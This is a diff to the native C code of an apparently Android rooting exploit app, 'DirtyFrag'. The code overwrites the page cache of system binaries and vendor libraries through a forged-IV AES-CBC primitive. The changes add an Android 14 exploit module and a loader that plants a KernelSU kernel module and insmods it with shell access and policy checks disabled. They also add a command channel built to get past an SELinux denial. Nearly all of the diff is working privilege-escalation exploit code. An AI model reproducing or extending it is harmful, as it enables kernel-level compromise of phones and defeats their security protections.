@@ -6,6 +6,7 @@
 #include <unistd.h>
 #include <fcntl.h>
 #include <errno.h>
+#include <stddef.h>
 #include <sched.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
@@ -56,7 +57,6 @@ void reportfmt(struct Reporter *r, const char *fmt, ...) {
 
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
 static char    *libcxx_ko_target;
-static uint8_t *libcxx_soft_reboot;
 
 /* SA parameters set by Java via nativeRunAll() before any patching. */
 static int      g_encap_port;
@@ -67,7 +67,8 @@ static uint8_t  g_hmac_key[32];
 static int      g_icv_len;    /* auth truncation in bytes (128-bit → 16) */
 static uint32_t g_seq = 1;   /* monotonically increasing per-write */
 int             g_fast_mode;  /* boot: skip serve window + cleanup */
-volatile int    g_window_close; /* load flow bitti: pencereyi erken kapat */
+int             g_load_kko;   /* run-34: patch KernelSU kko after success */
+volatile int    g_window_close; /* load flow done: close serve window early */
 
 /* IV = AES256_ECB_DEC(key, old_content) XOR desired
  * When kernel CBC-decrypts: plaintext = AES_DEC(key, ciphertext) XOR IV
@@ -301,11 +302,10 @@ extern char libcxx_data[];
 extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
 extern uint32_t libcxx_ko_target_off;
-extern uint32_t libcxx_soft_reboot_off;
 
 int find_hook_target(const char *lib, const char *sym,
-                     uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
-                     struct Reporter *reporter);
+                     uint64_t *hook, uint64_t *payload, uint64_t *payload_limit,
+                     uint32_t *first_insn, struct Reporter *reporter);
 
 asm(
     ".section .rodata\n"
@@ -327,6 +327,10 @@ asm(
     "dirtyfrag_ko_17_6_18_start:\n.incbin \"ko/dirtyfrag-android17-6.18.ko\"\ndirtyfrag_ko_17_6_18_end:\n"
     ".global dirtyfrag_ko_15_5_4_start\n.global dirtyfrag_ko_15_5_4_end\n"
     "dirtyfrag_ko_15_5_4_start:\n.incbin \"ko/dirtyfrag-android15-5.4.ko\"\ndirtyfrag_ko_15_5_4_end:\n"
+    ".global dirtyfrag_ko_14_5_4_start\n.global dirtyfrag_ko_14_5_4_end\n"
+    "dirtyfrag_ko_14_5_4_start:\n.incbin \"ko/dirtyfrag-android14-5.4.ko\"\ndirtyfrag_ko_14_5_4_end:\n"
+    ".global kko_start\n.global kko_end\n"
+    "kko_start:\n.incbin \"kko-kernelsu.ko\"\nkko_end:\n"
 );
 
 asm(
@@ -344,7 +348,9 @@ extern char dirtyfrag_ko_15_6_6_start[],  dirtyfrag_ko_15_6_6_end[];
 extern char dirtyfrag_ko_16_6_12_start[], dirtyfrag_ko_16_6_12_end[];
 extern char dirtyfrag_ko_17_6_18_start[], dirtyfrag_ko_17_6_18_end[];
 extern char dirtyfrag_ko_15_5_4_start[], dirtyfrag_ko_15_5_4_end[];
+extern char dirtyfrag_ko_14_5_4_start[], dirtyfrag_ko_14_5_4_end[];
 extern char splice_helper_start[], splice_helper_end[];
+extern char kko_start[], kko_end[];
 
 struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
 
@@ -359,6 +365,7 @@ static const struct KoImage *select_ko_image(int andr, int major, int minor) {
         {16, 6, 12, dirtyfrag_ko_16_6_12_start, dirtyfrag_ko_16_6_12_end},
         {17, 6, 18, dirtyfrag_ko_17_6_18_start, dirtyfrag_ko_17_6_18_end},
         {15, 5, 4, dirtyfrag_ko_15_5_4_start, dirtyfrag_ko_15_5_4_end},
+        {14, 5, 4, dirtyfrag_ko_14_5_4_start, dirtyfrag_ko_14_5_4_end},
     };
     const struct KoImage *fb = NULL;
     for (size_t i = 0; i < sizeof(imgs)/sizeof(imgs[0]); i++) {
@@ -484,6 +491,18 @@ static int patch_ko(struct Reporter *reporter) {
      * clean, recomputing IVs from current content each round. */
     int round;
     for (round = 0; round < 5; round++) {
+	if (round) {
+		/* self-heal (run-18/27 flake): reclaim can evict the
+		 * crash_dump64 page cache mid-patch; re-assert the helper
+		 * before retrying the ko so the bridge works again. */
+		char *sh2 = pad16(splice_helper_start,
+				  (size_t)(splice_helper_end - splice_helper_start),
+				  &sh_len_padded);
+		if (sh2) {
+			patch_checked(kCrashDump, sh2, sh_len_padded, 0, reporter);
+			free(sh2);
+		}
+	}
     REPORTLN("* patch #2 round %d (%s <- dirtyfrag.ko, %zu bytes)", round, libcxx_ko_target, ko_len_padded);
     ret = patch_file_cbc(libcxx_ko_target, ko_buf, ko_len_padded, 0, 1, reporter);
     if (ret) REPORTLN("patch #2 failed: %d", ret);
@@ -517,8 +536,8 @@ static int patch_hook(const char *lib, const char *sym,
                       char *stage_data, uint32_t stage_len, char *stage_start,
                       char *first_inst_copy,
                       struct Reporter *reporter, struct PatchRestore *restore) {
-    uint64_t hook_off, shell_off; uint32_t first_insn;
-    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn, reporter)) {
+    uint64_t hook_off, shell_off, cave_end; uint32_t first_insn;
+    if (find_hook_target(lib, sym, &hook_off, &shell_off, &cave_end, &first_insn, reporter)) {
         REPORTLN("find %s hook target failed", lib); return 1;
     }
     REPORTLN("%s hook=0x%lx shell=0x%lx len=%u", lib, hook_off, shell_off, stage_len);
@@ -537,6 +556,11 @@ static int patch_hook(const char *lib, const char *sym,
 
     size_t padded; char *buf = pad16(stage_data, stage_len, &padded);
     if (!buf) return -1;
+    if (cave_end == 0 || shell_off + padded > cave_end) {
+        REPORTLN("* %s payload cave too small: need %zuB at 0x%lx, cave end 0x%lx",
+                 lib, padded, shell_off, cave_end);
+        free(buf); return 1;
+    }
 
     if (restore) {
         restore->lib = lib;
@@ -618,18 +642,35 @@ static int has_marker(const char *p) { return access(p, F_OK) == 0; }
  * restore and crashes on wakeup. Human timing missed the window 3 nights
  * running, so the app now probes itself deterministically, in-window.
  * Pure libc, no JNI. reporter = nativeRunAll's `reporter` variable. */
+/* GXDH stage binds the ABSTRACT "sud" socket (no filesystem node: the
+ * mknod/`unix_mknod` SELinux check is denied while enforcing). Address
+ * length must be exact: offsetof(sun_path) + 1 (leading NUL) + 3 ("sud"). */
 static int sud_connect(void) {
     int fd = socket(AF_UNIX, SOCK_STREAM, 0);
     struct sockaddr_un a;
+    socklen_t alen;
     if (fd < 0) return -1;
     memset(&a, 0, sizeof(a));
     a.sun_family = AF_UNIX;
-    strcpy(a.sun_path, "/dev/.sud");
-    if (connect(fd, (struct sockaddr *)&a, sizeof(a)) < 0) {
+    a.sun_path[0] = '\0';
+    memcpy(a.sun_path + 1, "sud", 3);
+    alen = (socklen_t)(offsetof(struct sockaddr_un, sun_path) + 1 + 3);
+    if (connect(fd, (struct sockaddr *)&a, alen) < 0) {
         close(fd);
         return -1;
     }
     return fd;
+}
+
+/* One-shot command to the stage worker (fork-per-client server). */
+static int sud_send_cmd(const char *cmd) {
+    int fd = sud_connect();
+    size_t n = strlen(cmd);
+    ssize_t w;
+    if (fd < 0) return -1;
+    w = write(fd, cmd, n);
+    close(fd);
+    return (w == (ssize_t)n) ? 0 : -1;
 }
 static void auto_ladder(struct Reporter *reporter) {
     int fd;
@@ -654,6 +695,87 @@ static int is_fresh(const char *p, time_t t0) {
     return stat(p, &st) == 0 && st.st_mtime >= t0;
 }
 
+/* ===== run-34: KKO (KernelSU module) loader =========================
+ * Patches kernelsu.ko into the SAME vendor .so page cache as the stage
+ * ko (libcxx_ko_target). Runs right after the stage SUCCEEDED, while
+ * the DirtyFrag primitive is still alive. The stage's 'K' command (or
+ * its grandchild path) then insmods ko_target via vendor_modprobe.
+ * 481KB at the throttled pace (~1KB/s) = several minutes; sample verify
+ * (every 64th block) keeps the readback cost sane. */
+static int patch_kko(struct Reporter *reporter)
+{
+    if (!libcxx_ko_target || !libcxx_ko_target[0]) {
+        REPORTLN("kko: no ko_target set");
+        return -1;
+    }
+    size_t kko_len_padded = 0;
+    char *kko_buf = pad16(kko_start, (size_t)(kko_end - kko_start),
+                          &kko_len_padded);
+    if (!kko_buf) return -1;
+
+    REPORTLN("=== KKO: patch %s <- kernelsu.ko (%zu bytes) ===",
+             libcxx_ko_target, kko_len_padded);
+
+    /* run-35b: chunked resumable write. Clean-page reclaim evicts the
+     * crash_dump64 helper every ~4-5 min under boot pressure (observed
+     * run-35: rounds died at 17s/4.5min, never completing 481KB). A
+     * fresh helper per 32KB chunk means an eviction costs at most one
+     * chunk, and the round continues from the last boundary. */
+    const size_t KO_CHUNK = 32 * 1024;
+    int round;
+    for (round = 0; round < 5; round++) {
+        size_t done = 0;
+        int failed = 0;
+        while (done < kko_len_padded) {
+            size_t n = kko_len_padded - done;
+            if (n > KO_CHUNK) n = KO_CHUNK;
+            {
+                size_t sh2_len = 0;
+                char *sh2 = pad16(splice_helper_start,
+                                  (size_t)(splice_helper_end - splice_helper_start),
+                                  &sh2_len);
+                if (sh2) {
+                    patch_checked(kCrashDump, sh2, sh2_len, 0, reporter);
+                    free(sh2);
+                }
+            }
+            REPORTLN("* kko round %d @%zu/%zu", round, done, kko_len_padded);
+            int ret = patch_file_cbc(libcxx_ko_target, kko_buf + done, n,
+                                     (off_t)done, 1, reporter);
+            if (ret) {
+                REPORTLN("kko chunk failed at %zu: %d", done, ret);
+                failed = 1;
+                break;
+            }
+            done += n;
+        }
+        if (failed) {
+            usleep(200000);
+            continue;
+        }
+        size_t bad = 0, total = 0;
+        uint8_t rb[16];
+        for (size_t off = 0; off < kko_len_padded; off += 16 * 64) {
+            total++;
+            if (read_vendor_content((off_t)off, rb, reporter) != 0) {
+                bad++;
+                continue;
+            }
+            if (memcmp(rb, kko_buf + off, 16) != 0) bad++;
+        }
+        REPORTLN("kko verify (sampled 1/64): %zu/%zu bad", bad, total);
+        if (!bad) {
+            free(kko_buf);
+            REPORTLN("KKO: patched ok — stage 'K' will insmod it");
+            return 0;
+        }
+        usleep(200000);
+    }
+    free(kko_buf);
+    REPORTLN("KKO: patch FAILED");
+    return -1;
+}
+
 /* loadKsu bitti: 300sn pencereyi erken kapat (Launch Root'un penceresine
  * dokunmaz; bu baygi yalniz Java tarafindan set edilir). */
 JNIEXPORT void JNICALL
@@ -671,7 +793,8 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                                                jbyteArray hmacKey, jint icvLen,
                                                jint senderPort,
                                                jboolean softReboot,
-                                               jboolean fastMode) {
+                                               jboolean fastMode,
+                                               jboolean loadKko) {
     struct Reporter ro = {.env = env, .obj = reporter_obj}, *reporter = &ro;
 
     g_encap_port  = (int)encapPort;
@@ -691,13 +814,14 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     libcxx_ko_target   = libcxx_data + libcxx_ko_target_off;
     const char *p = (*env)->GetStringUTFChars(env, koTargetPath, NULL);
     if (p) {
-        strncpy(libcxx_ko_target, p, 63);
-        libcxx_ko_target[63] = '\0';
+        /* ko_target slot in libcxx.S is 40B total; force NUL within it */
+        strncpy(libcxx_ko_target, p, 39);
+        libcxx_ko_target[39] = '\0';
         (*env)->ReleaseStringUTFChars(env, koTargetPath, p);
     }
-    libcxx_soft_reboot = (uint8_t *)(libcxx_data + libcxx_soft_reboot_off);
-    *libcxx_soft_reboot = softReboot ? 1 : 0;
+    (void)softReboot;
     g_fast_mode = fastMode ? 1 : 0;
+    g_load_kko  = loadKko ? 1 : 0;
 
     struct PatchRestore libcxx_r = {0};
 
@@ -779,6 +903,31 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 rc = 0;
                 REPORTLN("***SUCCESS*** (daemon + ko confirmed, wb-closed: %s)",
                          saw_dfwb ? "YES" : "NO");
+                if (g_load_kko) {
+                    if (patch_kko(reporter) == 0) {
+                        /* The carrier now holds the KKO image; the stage's
+                         * 'K' command insmods it via vendor_modprobe with
+                         * nokprobe=1 allow_shell=1 nopolicy=1. */
+                        REPORTLN("* stage 'K': insmod carrier (kko image)");
+                        if (sud_send_cmd("K") == 0) {
+                            int live = 0, i;
+                            for (i = 0; i < 30 && !live; i++) {
+                                sleep(1);
+                                if (has_marker("/dev/dfINIT")) live = 1;
+                                else if (i && i % 10 == 0)
+                                    REPORTLN("(kko: insmod running... %ds)", i);
+                            }
+                            if (live)
+                                REPORTLN("***KKO LIVE*** kernelsu loaded (dpolicy armed)");
+                            else
+                                REPORTLN("KKO: insmod NOT confirmed (/dev/dfINIT missing)");
+                        } else {
+                            REPORTLN("KKO: 'K' command send FAILED");
+                        }
+                    } else {
+                        REPORTLN("KKO: patch failed; insmod skipped");
+                    }
+                }
                 auto_ladder(reporter);
                 /* Fast mode (boot): 300s serve BEKLENMEZ ama cleanup
                  * ILLAKI yapilir. Worker cleanup'ta olur (beklenen);
